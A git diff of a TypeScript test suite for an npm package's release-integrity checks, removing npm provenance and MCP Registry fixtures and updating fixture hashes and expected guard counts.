@@ -16,27 +16,8 @@ import { join } from "node:path";
 import { fileURLToPath } from "node:url";
 import { load } from "js-yaml";
 import ts from "typescript";
-import { describe, expect, it } from "vitest";
-// @ts-expect-error — .mjs release script has no declaration file; tests exercise its pure core.
-import {
-  assertChannelVersionAdvance,
-  assertMcpbAssetVersion,
-  assertReleaseTagMatchesVersion,
-  auditReleaseBodyFile,
-  candidateRunIds,
-  createReleaseBodyFile,
-  evaluateConvergentCount,
-  evaluateMcpbCandidateRun,
-  evaluateMcpbReleaseState,
-  evaluateMcpRegistryState,
-  evaluateNpmProvenanceAttestations,
-  evaluateNpmProvenanceContext,
-  evaluateNpmPublication,
-  evaluateReleaseChecks,
-  extractReleaseBody,
-  flattenPaginatedArrays,
-  flattenPaginatedField,
-  REQUIRED_RELEASE_CHECKS
+import { describe, expect, it } from "vitest";import {
+  assertChannelVersionAdvance, assertMcpbAssetVersion, assertReleaseTagMatchesVersion, auditReleaseBodyFile, candidateRunIds, createReleaseBodyFile, evaluateConvergentCount, evaluateMcpbCandidateRun, evaluateMcpbReleaseState, evaluateReleaseChecks, extractReleaseBody, flattenPaginatedArrays, flattenPaginatedField, REQUIRED_RELEASE_CHECKS
 } from "../scripts/check-release-integrity.mjs";
 // @ts-expect-error — .mjs safety helpers have no declaration file; the release invariant exercises their pure contract.
 import {
@@ -76,15 +57,22 @@ import {
 import { ReleaseMutationPlan } from "./release-mutation-plan.js";
 import {
   SPLIT_CONTRACT_SHA256,
+  SPLIT_FORBIDDEN_PUBLICATION_MARKERS,
+  SPLIT_FULL_ARCHIVE_MANIFEST_BINDING,
+  SPLIT_GITHUB_RELEASE_NEEDS,
   SPLIT_HANDOFF_FILES,
+  SPLIT_RELEASE_ASSET_ASSIGNMENT_BODY,
+  SPLIT_RELEASE_ASSET_INVENTORY,
+  SPLIT_RELEASE_DIRECTIVE_PATH,
   SPLIT_REVIEWED_IDENTITY_BODIES,
   SPLIT_STEP_OWNERS,
-  SPLIT_VERIFY_OUTPUTS
+  SPLIT_VERIFY_OUTPUTS,
+  SPLIT_VERIFY_STEP_NAMES
 } from "./release-split-contract-fixtures.ts";
 
-const SPLIT_FIXTURE_SHA256 = "8889597c1661ed8600bd48f7c9b8245e735cef117de15492e6ad77298d9087c1";
-const SPLIT_PROJECTION_SHA256 = "398cef08a0085f24e9cac997fe965cdda047806da0443ae6d8a95588559be1a6";
-const NPM_CI_CONTRACT_FIXTURE_SHA256 = "bea59759d59989c180afdc5e685a0b3234d14b2d098697c041173a6663a1435d";
+const SPLIT_FIXTURE_SHA256 = "d3c0ba21175284289c9ec7a0fb692a98c09f05ad92e79ad630dbb6fb4b6c1c2c";
+const SPLIT_PROJECTION_SHA256 = "09a1d02297d866dc732d4245cb9424b16ccffbfdb7f0f90c211907a006fbf1d9";
+const NPM_CI_CONTRACT_FIXTURE_SHA256 = "69e5f13bde5a016cde09e8037b6c6d3e225cca8c217912f0e6a07db8e44eaad7";
 
 interface WorkflowJob {
   id: number;
@@ -111,67 +99,6 @@ function runReleaseIntegrityCli(args: string[], input = "", extraEnv: Record<str
 }
 
 const TRUSTED_SOURCE_SHA = "252c54c0e0d4939c9f7b93470a4a2d7c7a0ac78c";
-const NPM_PROVENANCE_TAG = "v4.0.0-rc.2";
-const NPM_PROVENANCE_VERSION = "4.0.0-rc.2";
-const NPM_PROVENANCE_RUN_ID = "30726087813";
-const NPM_PROVENANCE_RUN_ATTEMPT = "2";
-const NPM_PROVENANCE_PUBLISH_PREDICATE = "https://github.com/npm/attestation/tree/main/specs/publish/v0.1";
-const NPM_PROVENANCE_SLSA_PREDICATE = "https://slsa.dev/provenance/v1";
-const NPM_PROVENANCE_SHA512_HEX = "ab".repeat(64);
-const NPM_PROVENANCE_INTEGRITY = `sha512-${Buffer.from(NPM_PROVENANCE_SHA512_HEX, "hex").toString("base64")}`;
-const NPM_PROVENANCE_PUBLISH_KEY_HINT = `SHA256:${Buffer.from("11".repeat(32), "hex").toString("base64").slice(0, -1)}`;
-const NPM_PROVENANCE_SIGNER_URI = `https://github.com/oomkapwn/enquire-mcp/.github/workflows/release.yml@refs/tags/${NPM_PROVENANCE_TAG}`;
-const NPM_PROVENANCE_OIDC_ISSUER = "https://token.actions.githubusercontent.com";
-const NPM_PROVENANCE_SLSA_CERTIFICATE_WITHOUT_ISSUER =
-  "MIICHjCCAYegAwIBAgIJAM7GhthLV625MA0GCSqGSIb3DQEBCwUAMBsxGTAXBgNVBAMMEGVucXVpcmUtbWNwLXRlc3QwHhcN" +
-  "MjYwODAyMTY1NzEwWhcNMzYwNzMwMTY1NzEwWjAbMRkwFwYDVQQDDBBlbnF1aXJlLW1jcC10ZXN0MIGfMA0GCSqGSIb3DQEB" +
-  "AQUAA4GNADCBiQKBgQCsgolKa0y13lWHBmx2SAtw01UvLQMslKIkltUINUnnjHkKFvTxuFQ/yR5/QVehxqld+eYZRK1mvGWR" +
-  "X2Jw5pXAZFxiXw4mcVL1XzLONm1SVVOlFbPaU2ZZS+LuhAHiVzqxa9G1OQrBGRODcU0x+PV8HXB4wUIvdgwUZQarh9qr4QID" +
-  "AQABo2owaDBmBgNVHREEXzBdhltodHRwczovL2dpdGh1Yi5jb20vb29ta2Fwd24vZW5xdWlyZS1tY3AvLmdpdGh1Yi93b3Jr" +
-  "Zmxvd3MvcmVsZWFzZS55bWxAcmVmcy90YWdzL3Y0LjAuMC1yYy4yMA0GCSqGSIb3DQEBCwUAA4GBAJHZcjzKxq76TBa8ctTk" +
-  "UdiF0P5Sn2ZczQ3kbmyHS6UI3SPUIWblfq6VKf2uLkwn7dhKm8ArJSF5w7ROo9KsqsF39BjZa2d7zwEtcSgaiilnng5rNPfk" +
-  "jxrjCrQ7Qi/3Ic+zNan75bVYilbvE7uNJ7q33QrieZ8Jl7pW3MfASf4o";
-const NPM_PROVENANCE_SLSA_CERTIFICATE =
-  "MIICWzCCAcSgAwIBAgIJAOoJfZTajzjgMA0GCSqGSIb3DQEBCwUAMBsxGTAXBgNVBAMMEGVucXVpcmUtbWNwLXRlc3QwHhcN" +
-  "MjYwODAyMTcwOTIyWhcNMzYwNzMwMTcwOTIyWjAbMRkwFwYDVQQDDBBlbnF1aXJlLW1jcC10ZXN0MIGfMA0GCSqGSIb3DQEB" +
-  "AQUAA4GNADCBiQKBgQDHWh5M6QghtpUHNJaXcUwO/OQRWp4aRIFQNkeuCOqGHANP4pS6THSPrX9UraD4KZts4JzGp9MY4XIF" +
-  "noIPB2IJuMeokTxFCtoXKN/TE1vuF1neXHSZHOqI2UbnkKD9VFGe9mGq/cAkcomRit65Oxr57/ePnU2zj9QKOSUmg+j64QID" +
-  "AQABo4GmMIGjMGYGA1UdEQRfMF2GW2h0dHBzOi8vZ2l0aHViLmNvbS9vb21rYXB3bi9lbnF1aXJlLW1jcC8uZ2l0aHViL3dv" +
-  "cmtmbG93cy9yZWxlYXNlLnltbEByZWZzL3RhZ3MvdjQuMC4wLXJjLjIwOQYKKwYBBAGDvzABAQQraHR0cHM6Ly90b2tlbi5h" +
-  "Y3Rpb25zLmdpdGh1YnVzZXJjb250ZW50LmNvbTANBgkqhkiG9w0BAQsFAAOBgQCfHNFSPWWSWPGP84oGNAQcyiSZoDGkbjbD" +
-  "DmxvijxxJaAy7su8MuY5r1hYIV0y8WCZtSx7N3AloHwIrAi5dcKF4sw9jQXHPTp1NbFezpCwQI3QOqTN7TNh5TMMGj0LcmHt" +
-  "vtzYxsnigvmamRlAdq6UwX3GV7bZpGo+8xQPjylS9w==";
-const NPM_PROVENANCE_SLSA_UTF8_ISSUER_CERTIFICATE =
-  "MIICXTCCAcagAwIBAgIJAIOLZcM2TTc6MA0GCSqGSIb3DQEBCwUAMBsxGTAXBgNVBAMMEGVucXVpcmUtbWNwLXRlc3QwHhcN" +
-  "MjYwODAyMTcwOTI5WhcNMzYwNzMwMTcwOTI5WjAbMRkwFwYDVQQDDBBlbnF1aXJlLW1jcC10ZXN0MIGfMA0GCSqGSIb3DQEB" +
-  "AQUAA4GNADCBiQKBgQDRwAlvNOQCo39187885umQjdbJVkquRXzV16yGNi/oG0DvKYJ5HqKIJct+NziQl2SaviD7jltC1Aa7" +
-  "aoDbtn51GmbPkcyVOpbm0CYyIR4iREsTrp+XLDMfITuuidis8sEDiIkveny41R8yEp47Rh356KiTDP2OwZG4mEWz1SKgfQID" +
-  "AQABo4GoMIGlMGYGA1UdEQRfMF2GW2h0dHBzOi8vZ2l0aHViLmNvbS9vb21rYXB3bi9lbnF1aXJlLW1jcC8uZ2l0aHViL3dv" +
-  "cmtmbG93cy9yZWxlYXNlLnltbEByZWZzL3RhZ3MvdjQuMC4wLXJjLjIwOwYKKwYBBAGDvzABCAQtDCtodHRwczovL3Rva2Vu" +
-  "LmFjdGlvbnMuZ2l0aHVidXNlcmNvbnRlbnQuY29tMA0GCSqGSIb3DQEBCwUAA4GBAFwJEDM2bhJkVFpYbM5KBAGKy3zsnjom" +
-  "EdHK18BBVUZeDrEFKboV9piz7IWJonAMsWdSQnD481xtLxazG6JPC9ocDqZBhS60Ft3q6KbGK4xh0t68o1ZJus9WNCv6BIcI" +
-  "iDODPllji3mFSbCvLf+ag+r1yL+EFt4+r3TZS2jaG00i";
-const NPM_PROVENANCE_SLSA_DUAL_ISSUER_CERTIFICATE =
-  "MIICmDCCAgGgAwIBAgIJALn2xJ4HhwaJMA0GCSqGSIb3DQEBCwUAMBsxGTAXBgNVBAMMEGVucXVpcmUtbWNwLXRlc3QwHhcN" +
-  "MjYwODAyMTcwOTM3WhcNMzYwNzMwMTcwOTM3WjAbMRkwFwYDVQQDDBBlbnF1aXJlLW1jcC10ZXN0MIGfMA0GCSqGSIb3DQEB" +
-  "AQUAA4GNADCBiQKBgQDOv9eiItDz1kWHAm4499OYbGrRgEfJBK4bZ3w0CIi29xnYBsDMwjQrFzRmnuGQ1/GWAcHmF0nXJhQq" +
-  "s11WD2jiRpRDEHHc+rFMCapF5S3A0V44S2MRFFcZiIm+hqJI9l9hpV81AAVWqUZ6hGAPgivXi+6MaeG+yt5S/aVKnQu+qwID" +
-  "AQABo4HjMIHgMGYGA1UdEQRfMF2GW2h0dHBzOi8vZ2l0aHViLmNvbS9vb21rYXB3bi9lbnF1aXJlLW1jcC8uZ2l0aHViL3dv" +
-  "cmtmbG93cy9yZWxlYXNlLnltbEByZWZzL3RhZ3MvdjQuMC4wLXJjLjIwOQYKKwYBBAGDvzABAQQraHR0cHM6Ly90b2tlbi5h" +
-  "Y3Rpb25zLmdpdGh1YnVzZXJjb250ZW50LmNvbTA7BgorBgEEAYO/MAEIBC0MK2h0dHBzOi8vdG9rZW4uYWN0aW9ucy5naXRo" +
-  "dWJ1c2VyY29udGVudC5jb20wDQYJKoZIhvcNAQELBQADgYEAJgHMhx+n2p3jRZ8R8AryWRDg3O0t1fXjupajuDxFm4iFF1qQ" +
-  "S2IqX75vPyZI1bWTfDNoviSp2WEcaa7+uFDNsS9joc0pePSRGtSTX7PhOUrNaSOic/wIoZpKFAFQORbIYuHtI7BijlBOJpuL" +
-  "BnDUXBxznOVOe6nCSPcB5r+mBDs=";
-const NPM_PROVENANCE_SLSA_MULTIPLE_SAN_CERTIFICATE =
-  "MIICezCCAeSgAwIBAgIJAJVveVbxIgu4MA0GCSqGSIb3DQEBCwUAMBsxGTAXBgNVBAMMEGVucXVpcmUtbWNwLXRlc3QwHhcN" +
-  "MjYwODAyMTcxMDAxWhcNMzYwNzMwMTcxMDAxWjAbMRkwFwYDVQQDDBBlbnF1aXJlLW1jcC10ZXN0MIGfMA0GCSqGSIb3DQEB" +
-  "AQUAA4GNADCBiQKBgQC1bQ3SzrjivVeeJATcGnIp0bolxed+7SEhBh44GY2AbXj/nLfpHEtDe7LXxpsVsSEE3wFbOK2VhLcn" +
-  "RXIc0LFxJweYny4HSbxua2/fA6O0Jpaqdv2XvHp2aH2RBYPA2YnPo2PqUnRHkwucccPwoXHoIyIdjtaJJ5ct09Q4+i4LGwID" +
-  "AQABo4HGMIHDMIGFBgNVHREEfjB8hltodHRwczovL2dpdGh1Yi5jb20vb29ta2Fwd24vZW5xdWlyZS1tY3AvLmdpdGh1Yi93" +
-  "b3JrZmxvd3MvcmVsZWFzZS55bWxAcmVmcy90YWdzL3Y0LjAuMC1yYy4yhh1odHRwczovL2V4YW1wbGUuaW52YWxpZC9leHRy" +
-  "YTA5BgorBgEEAYO/MAEBBCtodHRwczovL3Rva2VuLmFjdGlvbnMuZ2l0aHVidXNlcmNvbnRlbnQuY29tMA0GCSqGSIb3DQEB" +
-  "CwUAA4GBAGeIrS3YqdYzaVJPqPDvPgl80zC/5F+7VAkUsl8mdnQVaIVvfqbULNzAWIn9lEYZ1KlEQsJt9aVWn7TyFSoLZUsl" +
-  "ZHaHy57VsQPv5YXLOvtbLBFUfUJnpj27d4q0g/xR7gqqrtztbmp8+R8SP7dOpGMvVEYjLWPzc3SE1MbptfGb";
 const RELEASE_JOB_CLOCK_GUARD = `  local now remaining
   if ! now=$(/bin/date +%s) || ! [[ "$now" =~ ^[1-9][0-9]*$ ]]; then
     echo "::error::Current epoch is unavailable or malformed" >&2
@@ -189,23 +116,14 @@ const NPM_RESERVE_DEADLINE_GUARD = `${RELEASE_JOB_CLOCK_GUARD}\n  if [ "$remaini
 const rawClockGuard = (guard: string) => `          ${guard.split("\n").join("\n          ")}`;
 const RAW_GH_READ_DEADLINE_GUARD = `${rawClockGuard(RELEASE_JOB_CLOCK_GUARD)}
             if [ "$remaining" -le 10 ]; then`;
-const RAW_NPM_RESERVE_DEADLINE_GUARD = `${rawClockGuard(RELEASE_JOB_CLOCK_GUARD)}
-            if [ "$remaining" -lt "$required" ]; then`;
 const MUTATED_RAW_GH_READ_DEADLINE_GUARD = `${rawClockGuard(MUTATED_RELEASE_JOB_CLOCK_GUARD)}
             if [ "$remaining" -le 10 ]; then`;
-const MUTATED_RAW_NPM_RESERVE_DEADLINE_GUARD = `${rawClockGuard(MUTATED_RELEASE_JOB_CLOCK_GUARD)}
-            if [ "$remaining" -lt "$required" ]; then`;
-const GH_READ_GUARD_COUNT = 6;
-const GH_READ_HELPER_COUNT = 7;
-const GH_READ_API_CALL_COUNT = 47;
+const GH_READ_GUARD_COUNT = 4;
+const GH_READ_HELPER_COUNT = 5;
+const GH_READ_API_CALL_COUNT = 41;
 const RELEASE_DEADLINE_ENV_BINDING_COUNT = 2;
-const RELEASE_FIXTURE_GH_CONFIG_COUNT = 6;
-const RELEASE_FIXTURE_PROXY_UNSET_COUNT = 11;
-const RELEASE_FULL_GUARD_ENV_COUNT = 3;
-const RELEASE_SHELL_GUARD_ENV_COUNT = 8;
-const RELEASE_HARDENED_SHELL_COUNT = 15;
-const RELEASE_TLS_PIN_COUNT = 4;
-const RELEASE_RESERVE_GUARD_COUNT = 4;
+const RELEASE_FIXTURE_PROXY_UNSET_COUNT = 6;
+const RELEASE_HARDENED_SHELL_COUNT = 8;
 const RELEASE_SECRET_GITHUB_TOKEN_COUNT = 6;
 const RELEASE_SINGLETON_DECODER_COUNT = 2;
 const MCP_REGISTRY_STEP_NAME = "Publish exact stable manifest to MCP Registry with OIDC";
@@ -259,367 +177,8 @@ function releaseAsset(name: string, id: number) {
   };
 }
 
-function npmProvenanceContext() {
-  const exact = {
-    eventName: "push",
-    sha: TRUSTED_SOURCE_SHA,
-    ref: `refs/tags/${NPM_PROVENANCE_TAG}`,
-    refName: NPM_PROVENANCE_TAG,
-    refType: "tag",
-    repository: "oomkapwn/enquire-mcp",
-    repositoryId: "1227411427",
-    repositoryOwnerId: "274092130",
-    serverUrl: "https://github.com",
-    workflowRef: `oomkapwn/enquire-mcp/.github/workflows/release.yml@refs/tags/${NPM_PROVENANCE_TAG}`,
-    workflowSha: TRUSTED_SOURCE_SHA,
-    runId: NPM_PROVENANCE_RUN_ID,
-    runAttempt: NPM_PROVENANCE_RUN_ATTEMPT,
-    runnerEnvironment: "github-hosted"
-  };
-  return { declared: { ...exact }, runtime: { ...exact } };
-}
-
-function npmProvenanceSubject(
-  name = `pkg:npm/%40oomkapwn/enquire-mcp@${NPM_PROVENANCE_VERSION}`,
-  sha512 = NPM_PROVENANCE_SHA512_HEX
-) {
-  return [{ name, digest: { sha512 } }];
-}
-
-interface NpmPublishStatementOptions {
-  statementType?: string;
-  subject?: unknown;
-  predicateType?: string;
-  name?: string;
-  version?: string;
-  registry?: string;
-}
-
-function npmPublishStatement(options: NpmPublishStatementOptions = {}) {
-  return {
-    _type: options.statementType ?? "https://in-toto.io/Statement/v0.1",
-    subject: options.subject ?? npmProvenanceSubject(),
-    predicateType: options.predicateType ?? NPM_PROVENANCE_PUBLISH_PREDICATE,
-    predicate: {
-      name: options.name ?? "@oomkapwn/enquire-mcp",
-      version: options.version ?? NPM_PROVENANCE_VERSION,
-      registry: options.registry ?? "https://registry.npmjs.org"
-    }
-  };
-}
-
-interface NpmSlsaStatementOptions {
-  statementType?: string;
-  subject?: unknown;
-  predicateType?: string;
-  buildType?: string;
-  workflowRef?: string;
-  workflowRepository?: string;
-  workflowPath?: string;
-  eventName?: string;
-  repositoryId?: string;
-  repositoryOwnerId?: string;
-  dependencyUri?: string;
-  gitCommit?: string;
-  builderId?: string;
-  runId?: string;
-  runAttempt?: string;
-  invocationId?: string;
-}
-
-function npmSlsaStatement(options: NpmSlsaStatementOptions = {}) {
-  const runId = options.runId ?? NPM_PROVENANCE_RUN_ID;
-  const runAttempt = options.runAttempt ?? NPM_PROVENANCE_RUN_ATTEMPT;
-  return {
-    _type: options.statementType ?? "https://in-toto.io/Statement/v1",
-    subject: options.subject ?? npmProvenanceSubject(),
-    predicateType: options.predicateType ?? NPM_PROVENANCE_SLSA_PREDICATE,
-    predicate: {
-      buildDefinition: {
-        buildType: options.buildType ?? "https://slsa-framework.github.io/github-actions-buildtypes/workflow/v1",
-        externalParameters: {
-          workflow: {
-            ref: options.workflowRef ?? `refs/tags/${NPM_PROVENANCE_TAG}`,
-            repository: options.workflowRepository ?? "https://github.com/oomkapwn/enquire-mcp",
-            path: options.workflowPath ?? ".github/workflows/release.yml"
-          }
-        },
-        internalParameters: {
-          github: {
-            event_name: options.eventName ?? "push",
-            repository_id: options.repositoryId ?? "1227411427",
-            repository_owner_id: options.repositoryOwnerId ?? "274092130"
-          }
-        },
-        resolvedDependencies: [
-          {
-            uri: options.dependencyUri ?? `git+https://github.com/oomkapwn/enquire-mcp@refs/tags/${NPM_PROVENANCE_TAG}`,
-            digest: { gitCommit: options.gitCommit ?? TRUSTED_SOURCE_SHA }
-          }
-        ]
-      },
-      runDetails: {
-        builder: { id: options.builderId ?? "https://github.com/actions/runner/github-hosted" },
-        metadata: {
-          invocationId:
-            options.invocationId ??
-            `https://github.com/oomkapwn/enquire-mcp/actions/runs/${runId}/attempts/${runAttempt}`
-        }
-      }
-    }
-  };
-}
-
-interface NpmAttestationBundleOptions {
-  mediaType?: unknown;
-  verificationMaterial?: unknown;
-  payloadType?: unknown;
-  payload?: unknown;
-  signatures?: unknown;
-}
-
-function npmPublishVerificationMaterial() {
-  return {
-    publicKey: { hint: NPM_PROVENANCE_PUBLISH_KEY_HINT },
-    tlogEntries: [{}],
-    timestampVerificationData: {}
-  };
-}
-
-function npmSlsaVerificationMaterial(certificates: unknown[] = [{ rawBytes: NPM_PROVENANCE_SLSA_CERTIFICATE }]) {
-  return {
-    x509CertificateChain: { certificates },
-    tlogEntries: [{}],
-    timestampVerificationData: {}
-  };
-}
-
-function mutateNpmCertificateBytes(certificate: string, exactBytes: Buffer, replacementBytes: Buffer): string {
-  const certificateDer = Buffer.from(certificate, "base64");
-  const mutationOffset = certificateDer.indexOf(exactBytes);
-  if (
-    replacementBytes.length !== exactBytes.length ||
-    mutationOffset < 0 ||
-    certificateDer.indexOf(exactBytes, mutationOffset + 1) >= 0
-  ) {
-    throw new Error("test certificate mutation must replace one exact equal-length byte sequence");
-  }
-  replacementBytes.copy(certificateDer, mutationOffset);
-  return certificateDer.toString("base64");
-}
-
-function npmCertificateWithSignerUri(signerUri: string): string {
-  return mutateNpmCertificateBytes(
-    NPM_PROVENANCE_SLSA_CERTIFICATE,
-    Buffer.from(NPM_PROVENANCE_SIGNER_URI, "utf8"),
-    Buffer.from(signerUri, "utf8")
-  );
-}
-
-function npmAttestationBundle(
-  predicateType: string,
-  statement: Record<string, unknown>,
-  options: NpmAttestationBundleOptions = {}
-) {
-  const publish = predicateType === NPM_PROVENANCE_PUBLISH_PREDICATE;
-  const verificationMaterial = publish ? npmPublishVerificationMaterial() : npmSlsaVerificationMaterial();
-  return {
-    predicateType,
-    bundle: {
-      mediaType:
-        options.mediaType === undefined ? "application/vnd.dev.sigstore.bundle+json;version=0.2" : options.mediaType,
-      verificationMaterial:
-        options.verificationMaterial === undefined ? verificationMaterial : options.verificationMaterial,
-      dsseEnvelope: {
-        payloadType: options.payloadType === undefined ? "application/vnd.in-toto+json" : options.payloadType,
-        payload:
-          options.payload === undefined
-            ? Buffer.from(JSON.stringify(statement), "utf8").toString("base64")
-            : options.payload,
-        signatures:
-          options.signatures === undefined
-            ? [{ sig: "dGVzdA==", keyid: publish ? NPM_PROVENANCE_PUBLISH_KEY_HINT : "" }]
-            : options.signatures
-      }
-    }
-  };
-}
-
-interface NpmProvenanceReportOptions {
-  publish?: NpmPublishStatementOptions;
-  slsa?: NpmSlsaStatementOptions;
-  bundles?: unknown[];
-  targetOverrides?: Record<string, unknown>;
-  extraVerified?: unknown[];
-  invalid?: unknown[];
-  missing?: unknown[];
-  targetCopies?: number;
-}
-
-function npmProvenanceReport(options: NpmProvenanceReportOptions = {}) {
-  const bundles = options.bundles ?? [
-    npmAttestationBundle(NPM_PROVENANCE_PUBLISH_PREDICATE, npmPublishStatement(options.publish)),
-    npmAttestationBundle(NPM_PROVENANCE_SLSA_PREDICATE, npmSlsaStatement(options.slsa))
-  ];
-  const target = {
-    name: "@oomkapwn/enquire-mcp",
-    version: NPM_PROVENANCE_VERSION,
-    location: "node_modules/@oomkapwn/enquire-mcp",
-    registry: "https://registry.npmjs.org/",
-    attestations: {
-      url: `https://registry.npmjs.org/-/npm/v1/attestations/@oomkapwn%2fenquire-mcp@${NPM_PROVENANCE_VERSION}`,
-      provenance: { predicateType: NPM_PROVENANCE_SLSA_PREDICATE }
-    },
-    attestationBundles: bundles,
-    ...options.targetOverrides
-  };
-  const targetCopies = options.targetCopies ?? 1;
-  return {
-    invalid: options.invalid ?? [],
-    missing: options.missing ?? [],
-    verified: [
-      ...(options.extraVerified ?? []),
-      ...Array.from({ length: targetCopies }, () => ({ ...target, attestationBundles: [...bundles] }))
-    ]
-  };
-}
-
-function npmProvenanceExpected(
-  publishAttempted: boolean,
-  overrides: Partial<{
-    name: string;
-    version: string;
-    integrity: string;
-    sourceSha: string;
-    tag: string;
-    currentRunId: string;
-    currentRunAttempt: string;
-  }> = {}
-) {
-  return {
-    name: "@oomkapwn/enquire-mcp",
-    version: NPM_PROVENANCE_VERSION,
-    integrity: NPM_PROVENANCE_INTEGRITY,
-    sourceSha: TRUSTED_SOURCE_SHA,
-    tag: NPM_PROVENANCE_TAG,
-    publishAttempted,
-    currentRunId: NPM_PROVENANCE_RUN_ID,
-    currentRunAttempt: NPM_PROVENANCE_RUN_ATTEMPT,
-    ...overrides
-  };
-}
-
 const MCP_REGISTRY_NAME = "io.github.oomkapwn/enquire-mcp";
 const MCP_REGISTRY_PACKAGE = "@oomkapwn/enquire-mcp";
-const MCP_REGISTRY_VERSION = "4.0.0";
-const MCP_REGISTRY_OFFICIAL_META = "io.modelcontextprotocol.registry/official";
-const MCP_REGISTRY_BASE_URL = `https://registry.modelcontextprotocol.io/v0.1/servers/${encodeURIComponent(MCP_REGISTRY_NAME)}/versions`;
-
-function mcpRegistryServer(version = MCP_REGISTRY_VERSION, overrides: Record<string, unknown> = {}) {
-  return {
-    $schema: "https://static.modelcontextprotocol.io/schemas/2025-12-11/server.schema.json",
-    name: MCP_REGISTRY_NAME,
-    title: "enquire-mcp — local Obsidian memory for AI agents",
-    description: "Local Obsidian memory server with cited hybrid search.",
-    websiteUrl: "https://github.com/oomkapwn/enquire-mcp",
-    repository: {
-      url: "https://github.com/oomkapwn/enquire-mcp",
-      source: "github"
-    },
-    version,
-    packages: [
-      {
-        registryType: "npm",
-        identifier: MCP_REGISTRY_PACKAGE,
-        version,
-        transport: { type: "stdio" },
-        runtimeArguments: [
-          {
-            type: "positional",
-            valueHint: "subcommand",
-            value: "serve",
-            description: "Start the stdio MCP server",
-            isRequired: true,
-            format: "string"
-          },
-          {
-            type: "named",
-            name: "--vault",
-            description: "Path to the Obsidian vault",
-            isRequired: true,
-            format: "string"
-          }
-        ]
-      }
-    ],
-    ...overrides
-  };
-}
-
-function mcpRegistryRecordBody(
-  server: Record<string, unknown> = mcpRegistryServer(),
-  officialOverrides: Record<string, unknown> = {}
-) {
-  return JSON.stringify({
-    server,
-    _meta: {
-      [MCP_REGISTRY_OFFICIAL_META]: {
-        isLatest: true,
-        publishedAt: "2026-08-02T12:00:00Z",
-        status: "active",
-        statusChangedAt: "2026-08-02T12:00:00Z",
-        updatedAt: "2026-08-02T12:00:01Z",
-        ...officialOverrides
-      }
-    }
-  });
-}
-
-function mcpRegistryEnvelope(
-  target: "exact" | "latest",
-  overrides: Partial<{
-    requestUrl: string;
-    curlExit: number;
-    httpStatus: string;
-    contentType: string;
-    body: string;
-  }> = {}
-) {
-  return {
-    requestUrl:
-      target === "exact"
-        ? `${MCP_REGISTRY_BASE_URL}/${MCP_REGISTRY_VERSION}?include_deleted=true`
-        : `${MCP_REGISTRY_BASE_URL}/latest?include_deleted=true`,
-    curlExit: 0,
-    httpStatus: "200",
-    contentType: "application/json",
-    body: mcpRegistryRecordBody(),
-    ...overrides
-  };
-}
-
-function mcpRegistryNotFoundEnvelope(target: "exact" | "latest") {
-  return mcpRegistryEnvelope(target, {
-    httpStatus: "404",
-    contentType: "application/problem+json",
-    body: JSON.stringify({ detail: "Server not found", status: 404, title: "Not Found" })
-  });
-}
-
-function mcpRegistryState(
-  exact = mcpRegistryEnvelope("exact"),
-  latest = mcpRegistryEnvelope("latest"),
-  server: Record<string, unknown> = mcpRegistryServer()
-) {
-  return {
-    expected: {
-      server,
-      package: { name: MCP_REGISTRY_PACKAGE, version: MCP_REGISTRY_VERSION, mcpName: MCP_REGISTRY_NAME }
-    },
-    exact,
-    latest
-  };
-}
 
 type YamlRecord = Record<string, unknown>;
 
@@ -840,17 +399,6 @@ function mutationMatchCount(source: string, needle: string): number {
   }
 }
 
-/** Extract one exact set of positive integer captures for a structural timing contract. */
-function exactPositiveIntegerCaptures(source: string, pattern: RegExp, expectedCaptures: number): number[] | null {
-  if (!pattern.global || !Number.isSafeInteger(expectedCaptures) || expectedCaptures < 1) return null;
-  const matches = [...source.matchAll(pattern)];
-  if (matches.length !== 1) return null;
-  const captures = matches[0]?.slice(1) ?? [];
-  if (captures.length !== expectedCaptures) return null;
-  const values = captures.map(Number);
-  return values.every((value) => Number.isSafeInteger(value) && value > 0) ? values : null;
-}
-
 /** Require an exact live source shape before applying a structural-test mutation. */
 function assertMutationPreconditions(source: string, needle: string, expectedOccurrences: number): void {
   if (!Number.isSafeInteger(expectedOccurrences) || expectedOccurrences < 1) {
@@ -939,13 +487,10 @@ const RELEASE_MUTATION_MATRIX_START = [
   "    const releaseWorkflow = readFileSync(",
   'new URL("../.github/workflows/release.yml", import.meta.url), "utf8");'
 ].join("");
-const RELEASE_MUTATION_SELF_CONTROL_COUNT = 21;
-const RELEASE_MUTATION_PROJECT_FIRST_COUNT = 590;
-const RELEASE_MUTATION_PROJECT_ALL_COUNT = 27;
+const RELEASE_MUTATION_SELF_CONTROL_COUNT = 20;
+const RELEASE_MUTATION_PROJECT_FIRST_COUNT = 310;
+const RELEASE_MUTATION_PROJECT_ALL_COUNT = 20;
 const RELEASE_MUTATION_PROJECT_TOTAL_COUNT = RELEASE_MUTATION_PROJECT_FIRST_COUNT + RELEASE_MUTATION_PROJECT_ALL_COUNT;
-const RELEASE_MUTATION_PROJECT_ROOT_COUNT = 592;
-const RELEASE_MUTATION_PROJECT_EXPECTATION_COUNT = 597;
-const RELEASE_MUTATION_PROJECT_DEPENDENCY_ONLY_COUNT = 25;
 const RELEASE_MUTATION_REGISTRY_ADAPTER_PROPERTY = "registryEvaluatorProblems";
 const RELEASE_MUTATION_REGISTRY_STEP_ADAPTER_PROPERTY = "registryStepProblems";
 const RELEASE_MUTATION_NPM_ADAPTER_PROPERTY = "npmContractProblems";
@@ -974,9 +519,9 @@ const RELEASE_MUTATION_DECLARATIVE_STATUS_PROPERTIES: ReadonlySet<string> = new 
 const RELEASE_MUTATION_EXPECT_STATIC_METHODS: ReadonlySet<string> = new Set(["arrayContaining", "stringMatching"]);
 
 const RELEASE_TRANSACTION_EXPECTED_PROBLEM_RUNS: ReadonlyArray<readonly [problem: string, count: number]> = [
-  ["token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection", 2],
+  ["token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection", 1],
   ["GitHub Release transaction must execute only one exact hash-pinned in-memory script snapshot", 5],
-  ["token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection", 10],
+  ["token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection", 4],
   ["GitHub Release transaction must execute only one exact hash-pinned in-memory script snapshot", 2],
   ["GitHub latest-release absence must be one strict HTTP identity, never stderr text", 6],
   ["every release snapshot must bind the exact canonical title and CHANGELOG body", 1],
@@ -1209,9 +754,9 @@ function releaseTransactionExpectationIdentityProblems(source: string): string[]
   if (detectorWrites !== 0) {
